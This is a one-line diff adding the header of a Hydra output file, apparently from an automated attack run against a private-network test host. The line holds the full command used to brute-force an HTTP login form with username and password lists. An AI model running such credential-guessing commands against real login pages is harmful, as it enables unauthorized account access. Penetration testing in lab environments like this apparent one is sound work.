@@ -1,0 +1,1 @@
+# Hydra v9.8dev run at 2026-12-03 11:00:02 on 192.168.100.236 http-post-form (hydra -L /tmp/tmp.uTkkeBDG92 -P /tmp/tmp.x7vE5Sm2gI -s 8080 -f -o runs/attack/sa-twin-2-20261203T035949Z/hydra-20261203T035955Z.txt 192.168.100.236 http-post-form /login:username=^USER^&password=^PASS^:1=:F=Username atau password salah)
